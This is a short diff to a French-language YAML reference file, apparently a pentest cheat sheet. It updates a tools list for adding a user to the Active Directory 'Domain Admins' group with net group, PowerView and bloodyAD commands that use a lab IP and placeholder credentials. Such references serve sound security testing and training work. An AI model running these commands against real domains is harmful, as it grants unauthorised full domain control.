@@ -46,4 +46,4 @@ sections:
   - titre: Outils
     points:
       - "`net group \"Domain Admins\" utilisateur /add /domain`"
-      - "PowerView `Add-DomainGroupMember -Identity \"Domain Admins\" -Members utilisateur`"
+      - "PowerView `Add-DomainGroupMember -Identity 'Domain Admins' -Members utilisateur -Verbose` ; BloodyAD `bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp add groupMember 'Domain Admins' utilisateur` (LDAPS requis si le canal doit être signé)."
